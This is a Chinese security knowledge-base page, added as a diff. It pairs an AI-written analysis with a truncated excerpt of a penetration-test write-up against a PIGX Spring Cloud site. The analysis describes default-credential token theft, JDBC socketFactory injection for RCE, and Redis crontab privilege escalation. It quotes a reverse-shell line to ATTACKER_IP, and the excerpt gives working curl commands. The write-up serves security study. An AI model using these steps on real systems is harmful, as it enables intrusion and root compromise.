@@ -1,0 +1,321 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>利用PIGX框架JDBC参数注入漏洞实现RCE并借助Redis写Crontab提权Root - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>利用PIGX框架JDBC参数注入漏洞实现RCE并借助Redis写Crontab提权Root</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-12-15
+ · 作者：tangkaixing · <a href="https://xz.aliyun.com/news/93677" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：权限提升、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+本文记录了一次针对某企业官网的授权渗透测试全过程（内容已脱敏）。目标部署于云服务器，后台采用基于 Spring Cloud 的 PIGX 微服务框架构建。攻击者从目录扫描入手，通过遗留 Swagger API 文档泄露获取完整接口结构，依次利用框架默认凭据突破认证、JDBC 连接参数注入实现远程代码执行（RCE），获得普通用户权限后从环境变量中发现 Redis 口令，最终借助以 root 身份运行的 Redis 写入 crontab 完成权限提升，并通过 SSH 密钥实现持久化。
+
+时间线：
+1. 信息收集：nmap 确认 22/80/443 端口开放（nginx/1.16.1），dirsearch 目录扫描发现遗留 Swagger 文档 /api/admin/v3/api-docs（529KB OpenAPI 3.0 规范）；
+2. 接口分析：识别出数据源配置接口 /api/admin/dsconf，服务端会根据参数发起 JDBC 连接，存在潜在注入面；
+3. 认证突破：利用 PIGX 框架默认 OAuth2 客户端凭据 pig:pig，通过 client_credentials 授权模式获取 Bearer Token；
+4. 注入验证：在 dsName 字段注入 connectTimeout=2，响应时间从 10.31s 降至 2.29s，确认 JDBC 连接参数注入成立；DNSLog 对比测试确认 url 字段被忽略、host 字段生效；
+5. RCE：注入 socketFactory=ClassPathXmlApplicationContext 及 socketFactoryArg（远程恶意 XML 地址），通过 ProcessBuilder 执行命令；
+6. 反弹 Shell：获取普通用户权限；
+7. 主机信息收集：env 命令发现环境变量泄露 Redis 密码（REDIS_PWD），Redis 5.0.3 以 root 身份运行于 63791 端口；
+8. 提权尝试受挫：PwnKit（CVE-2021-4034）已 backport 修复、Dirty COW（CVE-2016-5195）已修补、Redis Lua 严格模式禁用 os/io 模块；
+9. 权限提升：Redis CONFIG SET 修改数据目录至 /etc/cron.d 并 SAVE 写入恶意 crontab，cron 以 root 身份执行反弹 shell；
+10. 持久化：获取 root 权限后植入 SSH 密钥实现持久化访问。
+
+攻击原理：
+1. JDBC 连接参数注入：PostgreSQL/HighGo JDBC 驱动将 dsName 中的 ? 与 &amp; 解析为连接属性分隔符，服务端未过滤特殊字符，攻击者可注入任意驱动连接参数；
+2. socketFactory 任意类实例化 RCE：JDBC 驱动的 socketFactory 参数允许指定任意类名实例化，目标存在 Spring 框架时可指定 org.springframework.context.support.ClassPathXmlApplicationContext，通过 socketFactoryArg 传入远程 XML URL，加载含恶意 Bean（java.lang.ProcessBuilder + init-method=&#34;start&#34;）的配置实现命令执行；
+3. Redis 提权（权限提升核心）：Redis 密码经环境变量泄露且服务以 root 身份运行，通过 CONFIG SET dir /etc/cron.d 与 CONFIG SET dbfilename 修改 RDB 快照落盘路径，SAVE 命令将含 &#34;* * * * * root bash -i &gt;&amp; /dev/tcp/ATTACKER_IP/6688 0&gt;&amp;1&#34; 的数据写入 crontab 文件，由 cron 守护进程以 root 权限周期性执行反弹 shell，同时该 crontab 本身构成一种主机持久化机制；
+4. 持久化：攻击链最终以 SSH 密钥植入完成对沦陷主机的持久化控制。
+
+攻击详情：
+- 认证绕过：Basic Auth 头携带 base64(pig:pig)，配合 TENANT-ID: 1 与 grant_type=client_credentials&amp;scope=server 直接换取有效令牌（有效期 43199 秒）；
+- 注入验证方法：使用保留测试地址 192.0.2.1 作为不可达主机，通过时间差旁信道证明注入参数被驱动解析生效；
+- RCE 触发细节：恶意 XML 托管于 httpbin.org/base64/（无查询字符串的只读地址）；socketFactoryArg 中的 URL 必须全量编码，特别是 + 必须编码为 %2B，否则被解析为空格导致加载失败；
+- 主机侧侦察：env | grep -i redis 发现 REDIS_HOST/REDIS_PWD/REDIS_PORT；通过 /proc/&lt;pid&gt;/cmdline 与 systemctl cat redis 确认服务运行身份及 PrivateTmp=true 配置；
+- 提权前置验证：先写入无害文件 testcron 至 /etc/cron.d，通过 ls -la 确认文件以 root 属主创建（-rw-r--r-- 1 root root），验证任意文件写入能力后再植入恶意定时任务 rootshell；
+- 失败路径记录：pkexec 0.112 已修复 PwnKit、Dirty COW mmap 失败、Redis Lua 沙箱返回 nonexistent global variable &#39;os&#39;。
+
+攻击特征：
+1. 完整杀伤链：初始访问（API 文档泄露+默认凭据）→ 执行与利用（JDBC 注入 RCE）→ 权限提升（Redis 写 crontab 提权 root）→ 持久化（SSH 密钥），覆盖从外网信息收集到 root 权限的全流程；
+2. 旁信道与带外验证：以响应时间差验证参数注入、以 DNSLog 验证字段生效性，体现严谨的漏洞确认方法论；
+3. 默认凭据依赖：利用 PIGX 框架开箱即用的 pig:pig 客户端凭据，无需暴力破解；
+4. 环境变量泄露作为提权跳板：Redis 口令经 env 命令直接获取，属于典型的配置管理缺陷；
+5. 提权路径选择逻辑：内核漏洞与 Lua 沙箱均受阻后，转向&#34;root 运行的服务 + 任意文件写&#34;组合（Redis CONFIG SET + SAVE 落地 crontab），是经典的主机权限提升路径；
+6. 编码细节敏感性：+/%2B 编码陷阱、base64 托管规避查询字符串等实战细节；
+7. 多层防御失效叠加：生产环境 Swagger 暴露、默认凭据未修改、JDBC 参数未过滤特殊字符、Redis 以 root 运行、弱口令明文存于环境变量等缺陷共同构成完整攻击面。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T18:19:15</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">声明
+：本文仅用于技术研究与安全交流，所有内容已做脱敏处理。涉及资产已获得授权测试，请勿用于非法用途。
+概述
+一次目录扫描和一个遗留的 Swagger API 文档，开启一场从信息收集到服务器沦陷的完整攻击序幕。本次文章分享记录了对某企业官网的渗透测试全过程。通过目录扫描发现目标暴露的
+/api/admin/v3/api-docs
+接口，由此获取了完整的后台 API 结构。随后利用 PIGX 微服务框架的默认凭据突破认证，发现数据源配置接口的 JDBC 参数注入漏洞，通过
+socketFactory
+任意类实例化实现远程代码执行（RCE）。通过最简单捡漏发现环境变量中泄露的 Redis 密码，利用 Redis 写文件功能完成权限提升，成功获取 root 权限。
+正文：挖掘细节
+一、信息收集：从官网到遗留API文档
+目标是一个企业官网，部署在某云服务器上。首先进行常规信息收集：
+# 基础信息
+nmap -sV -p 80,443,22 target.com
+# 开放端口：22(SSH), 80(HTTP), 443(HTTPS)
+# 服务：nginx/1.16.1
+​
+# 目录扫描
+dirsearch -u https://www.target.com -e php,html,js,json -t 50
+关键发现：遗留API文档
+目录扫描结果中，发现一个敏感路径：
+[13:24:15] 200 -  529KB - /api/admin/v3/api-docs
+[13:24:16] 200 -  12KB  - /api/admin/doc.html
+[13:24:18] 404 -  0B    - /api/admin/actuator/env
+访问
+/api/admin/v3/api-docs
+，返回完整的 OpenAPI 3.0 规范文档，包含 529KB 的接口定义。这是典型的 Swagger 文档泄露，暴露了后台管理接口的完整结构。
+二、接口分析：从API文档到敏感功能点
+通过分析 API 文档，发现以下关键接口：
+接口路径
+方法
+功能描述
+认证要求
+/api/admin/oauth2/token
+POST
+OAuth2 令牌获取
+Basic Auth
+/api/admin/dsconf
+POST
+数据源配置保存
+Bearer Token
+/api/admin/dsconf/list
+GET
+数据源列表查询
+Bearer Token
+/api/admin/dsconf/page
+GET
+数据源分页查询
+Bearer Token
+/api/admin/sys/user/info
+GET
+用户信息
+Bearer Token
+重点分析
+/api/admin/dsconf
+接口：
+从 API 文档中提取的请求参数：
+{
+  &#34;name&#34;: &#34;数据源名称&#34;,
+  &#34;dsType&#34;: &#34;数据库类型(pg/mysql/oracle/highgo等)&#34;,
+  &#34;host&#34;: &#34;主机地址&#34;,
+  &#34;port&#34;: 5432,
+  &#34;dsName&#34;: &#34;数据库名称&#34;,
+  &#34;username&#34;: &#34;用户名&#34;,
+  &#34;password&#34;: &#34;密码&#34;,
+  &#34;url&#34;: &#34;JDBC URL(可选)&#34;
+}
+#该接口用于配置数据源连接，服务端会根据参数发起 JDBC 连接。如果参数未过滤，是很有可能存在注入风险。
+三、突破认证：默认凭据获取令牌
+测试发现
+/api/admin/dsconf
+接口需要 Bearer Token 认证：
+# 无Token访问
+curl -s -X POST &#39;https://www.target.com/api/admin/dsconf&#39; \
+  -H &#39;Content-Type: application/json&#39; \
+  --data &#39;{&#34;name&#34;:&#34;test&#34;}&#39;
+​
+# 返回：HTTP 424
+# {&#34;code&#34;:1,&#34;msg&#34;:&#34;用户凭证已过期&#34;,&#34;data&#34;:null,&#34;ok&#34;:false}
+突破口：PIGX 框架默认客户端凭据
+从 泄露API 文档的认证说明中，发现该系统集成的是 PIGX 微服务框架。然后PIGX 是默认使用
+pig:pig
+作为 OAuth2 客户端凭据：
+# 使用默认凭据获取 Token
+curl -s -X POST &#39;https://www.target.com/api/admin/oauth2/token&#39; \
+  -H &#34;Authorization: Basic $(echo -n &#39;pig:pig&#39; | base64)&#34; \
+  -H &#39;TENANT-ID: 1&#39; \
+  --data &#39;grant_type=client_credentials&amp;scope=server&#39;
+​
+# 成功返回：
+# {
+#   &#34;access_token&#34;:&#34;a1b2c3d4-e5f6-7890-abcd-ef1234567890&#34;,
+#   &#34;scope&#34;:&#34;server&#34;,
+#   &#34;token_type&#34;:&#34;Bearer&#34;,
+#   &#34;expires_in&#34;:43199
+# }
+四、开始测试：JDBC 连接参数注入
+获得令牌后，当然就开始测试数据源配置接口的安全性。
+测试用例 1：基础连接测试
+# 使用 TEST-NET 地址（192.0.2.1）测试连接行为
+curl -s -o /tmp/r1.body -w &#34;HTTP %{http_code} | Time: %{time_total}s | Size: %{size_download}B\n&#34; \
+  -m 60 -X POST &#39;https://www.target.com/api/admin/dsconf&#39; \
+  -H &#34;Authorization: Bearer $TOKEN&#34; \
+  -H &#39;TENANT-ID: 1&#39; \
+  -H &#39;Content-Type: application/json&#39; \
+  --data &#39;{
+    &#34;name&#34;:&#34;test1&#34;,
+    &#34;dsType&#34;:&#34;pg&#34;,
+    &#34;host&#34;:&#34;192.0.2.1&#34;,
+    &#34;port&#34;:5432,
+    &#34;dsName&#34;:&#34;postgres&#34;,
+    &#34;username&#34;:&#34;postgres&#34;,
+    &#34;password&#34;:&#34;postgres&#34;
+  }&#39;
+​
+# 输出：HTTP 500 | Time: 10.313619s | Size: 78B
+# 响应体：{&#34;code&#34;:1,&#34;msg&#34;:&#34;数据库配置错误，链接失败&#34;,&#34;data&#34;:null,&#34;ok&#34;:false}
+测试用例 2：参数注入测试
+尝试在
+dsName
+中注入 JDBC 连接参数：
+# 注入 connectTimeout 参数
+curl -s -o /tmp/r2.body -w &#34;HTTP %{http_code} | Time: %{time_total}s | Size: %{size_download}B\n&#34; \
+  -m 60 -X POST &#39;https://www.target.com/api/admi
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
